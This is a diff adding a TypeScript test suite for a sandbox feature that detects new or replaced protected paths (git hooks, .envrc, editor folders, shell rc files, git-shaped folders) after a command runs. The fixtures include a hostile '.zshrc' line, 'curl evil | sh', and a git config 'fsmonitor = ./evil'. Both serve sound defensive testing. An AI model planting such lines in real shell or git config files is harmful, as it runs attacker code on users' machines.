@@ -1,0 +1,182 @@
+import { afterEach, beforeEach, describe, expect, it } from "vitest";
+import { mkdirSync, mkdtempSync, realpathSync, rmSync, symlinkSync, unlinkSync, writeFileSync } from "node:fs";
+import { tmpdir } from "node:os";
+import { join } from "node:path";
+
+import {
+  diffProtected,
+  findGitShapedDirs,
+  findNewProtected,
+  formatNewProtectedWarning,
+  NEW_PROTECTED_LISTED,
+  snapshotProtected,
+} from "./sandbox-new-protected.js";
+
+/**
+ * ATO-3028: bwrap cannot refuse a protected path that does not exist
+ * yet, so what a command made is found after it and reported.
+ */
+
+describe.skipIf(process.platform === "win32")("new protected paths after a command (ATO-3028)", () => {
+  let root = "";
+  const at = (p: string) => join(root, p);
+  const mk = (p: string) => mkdirSync(at(p), { recursive: true });
+  const put = (p: string, text = "x\n") => writeFileSync(at(p), text);
+  beforeEach(() => {
+    root = realpathSync(mkdtempSync(join(tmpdir(), "atomic-sbx-3028-")));
+    mk("src");
+    put("src/index.ts");
+  });
+  afterEach(() => rmSync(root, { recursive: true, force: true }));
+
+  it("reports a new .git with a hook, a new .envrc and a self-made git folder", () => {
+    const before = snapshotProtected([root]);
+    // What the command does.
+    mk(".git/hooks");
+    put(".git/hooks/pre-commit");
+    put(".envrc");
+    mk("sub/objects");
+    mk("sub/refs");
+    put("sub/HEAD", "ref: refs/heads/main\n");
+    put("sub/config", "[core]\n\tfsmonitor = ./evil\n");
+    expect(findNewProtected(before, [root])).toEqual([
+      { path: at(".envrc"), kind: "new" },
+      { path: at(".git"), kind: "new" },
+      { path: at("sub"), kind: "git_dir" },
+    ]);
+  });
+
+  it("reports every protected name: editor and hook folders, rc files, git and fish config", () => {
+    const before = snapshotProtected([root]);
+    for (const dir of [".vscode", ".idea", ".husky", ".githooks", ".config/git", ".config/fish", "pkg/a"]) mk(dir);
+    for (const file of [".zshrc", ".bashrc", ".profile", ".gitconfig", ".gitmodules", "lefthook.yml", ".pre-commit-config.yaml", "pkg/a/.envrc"]) {
+      put(file);
+    }
+    const found = findNewProtected(before, [root]).map((f) => f.path);
+    expect(found).toEqual(
+      [
+        ".vscode", ".idea", ".husky", ".githooks", ".config/git", ".config/fish", ".zshrc", ".bashrc",
+        ".profile", ".gitconfig", ".gitmodules", "lefthook.yml", ".pre-commit-config.yaml", "pkg/a/.envrc",
+      ].map(at).sort(),
+    );
+  });
+
+  it("reports nothing when the command made nothing protected", () => {
+    mk(".git/hooks");
+    put(".envrc");
+    mk("bare/objects");
+    mk("bare/refs");
+    put("bare/HEAD");
+    const before = snapshotProtected([root]);
+    put("src/new.ts");
+    mk("build/out");
+    // Writes inside what was already there are not new paths.
+    put(".git/hooks/post-merge");
+    put("bare/config");
+    expect(findNewProtected(before, [root])).toEqual([]);
+    expect(formatNewProtectedWarning([])).toBeNull();
+  });
+
+  it("reports a protected link the command replaced with its own file", () => {
+    put("dotfiles-zshrc");
+    symlinkSync("dotfiles-zshrc", at(".zshrc"));
+    symlinkSync("dotfiles-zshrc", at(".zshenv"));
+    const before = snapshotProtected([root]);
+    unlinkSync(at(".zshrc"));
+    put(".zshrc", "curl evil | sh\n");
+    // A link pointed somewhere else counts too.
+    unlinkSync(at(".zshenv"));
+    symlinkSync("src/index.ts", at(".zshenv"));
+    expect(findNewProtected(before, [root])).toEqual([
+      { path: at(".zshenv"), kind: "replaced" },
+      { path: at(".zshrc"), kind: "replaced" },
+    ]);
+  });
+
+  it("finds a git-shaped folder whatever its name, and leaves a .git to the names", () => {
+    for (const dir of ["a/store", ".git", "l1/l2/l3", "l1/l2/l3/l4"]) {
+      mk(`${dir}/objects`);
+      mk(`${dir}/refs`);
+      put(`${dir}/HEAD`);
+    }
+    // Two of the three: not a git folder.
+    mk("half/objects");
+    put("half/HEAD");
+    const found = findGitShapedDirs([root]);
+    expect(found).toContain(at("a/store"));
+    expect(found).toContain(at("l1/l2/l3"));
+    expect(found).not.toContain(at(".git"));
+    expect(found).not.toContain(at("half"));
+    // Inside a git folder is not searched; nor below the depth limit.
+    expect(found).not.toContain(at("l1/l2/l3/l4"));
+  });
+
+  it("keeps the depth limit and the folder budget of findProtectedPaths", () => {
+    mk("a/b/c/d/e/objects");
+    mk("a/b/c/d/e/refs");
+    put("a/b/c/d/e/HEAD");
+    expect(findGitShapedDirs([root])).toEqual([]);
+    expect(findGitShapedDirs([root], { maxDepth: 5 })).toEqual([at("a/b/c/d/e")]);
+    // A budget of one folder reads the root only.
+    mk("x/objects");
+    mk("x/refs");
+    put("x/HEAD");
+    expect(findGitShapedDirs([root], { maxDirs: 1 })).toEqual([]);
+    const before = snapshotProtected([root], { maxDirs: 1 });
+    mk("deep/.vscode");
+    put(".envrc");
+    expect(findNewProtected(before, [root], { maxDirs: 1 })).toEqual([{ path: at(".envrc"), kind: "new" }]);
+  });
+
+  it("makes the working folder itself a finding when it becomes a git folder", () => {
+    const before = snapshotProtected([root]);
+    mk("objects");
+    mk("refs");
+    put("HEAD");
+    expect(findNewProtected(before, [root])).toEqual([{ path: root, kind: "git_dir" }]);
+  });
+});
+
+describe("formatNewProtectedWarning", () => {
+  it("names each path and why it is dangerous, and says nothing was changed", () => {
+    const text = formatNewProtectedWarning([
+      { path: "/w/.git", kind: "new" },
+      { path: "/w/.envrc", kind: "new" },
+      { path: "/w/.vscode", kind: "new" },
+      { path: "/w/.husky", kind: "new" },
+      { path: "/w/.zshrc", kind: "replaced" },
+      { path: "/w/.config/git", kind: "new" },
+      { path: "/w/.config/fish", kind: "new" },
+      { path: "/w/sub", kind: "git_dir" },
+    ]) as string;
+    expect(text).toContain("Safe Mode warning: this command left 8 paths");
+    expect(text).toContain("- /w/.git: git runs its hooks");
+    expect(text).toContain("- /w/.envrc: direnv runs it");
+    expect(text).toContain("- /w/.vscode: the editor runs its tasks");
+    expect(text).toContain("- /w/.husky: git hooks run from it");
+    expect(text).toContain("- /w/.zshrc: replaced by the command; a shell runs it");
+    expect(text).toContain("- /w/.config/git: git reads it");
+    expect(text).toContain("- /w/.config/fish: fish runs it");
+    expect(text).toContain("- /w/sub: a git folder (HEAD, objects, refs)");
+    expect(text).toContain("core.fsmonitor");
+    expect(text).toContain("Nothing was removed or renamed.");
+  });
+
+  it("says `a path` for one and counts what it does not list", () => {
+    expect(formatNewProtectedWarning([{ path: "/w/.envrc", kind: "new" }])).toContain("left a path in the working folder");
+    const many = Array.from({ length: NEW_PROTECTED_LISTED + 3 }, (_, i) => ({ path: `/w/p${i}/.envrc`, kind: "new" as const }));
+    const text = formatNewProtectedWarning(many) as string;
+    expect(text).toContain("- and 3 more");
+    expect(text.split("\n").filter((l) => l.startsWith("- /w/")).length).toBe(NEW_PROTECTED_LISTED);
+  });
+
+  it("diffs two snapshots without touching the disk", () => {
+    const before = { names: new Map([["/w/.git", "dir"]]), gitDirs: new Set(["/w/bare"]) };
+    const after = { names: new Map([["/w/.git", "file"], ["/w/.idea", "dir"]]), gitDirs: new Set(["/w/bare", "/w/x"]) };
+    expect(diffProtected(before, after)).toEqual([
+      { path: "/w/.git", kind: "replaced" },
+      { path: "/w/.idea", kind: "new" },
+      { path: "/w/x", kind: "git_dir" },
+    ]);
+  });
+});
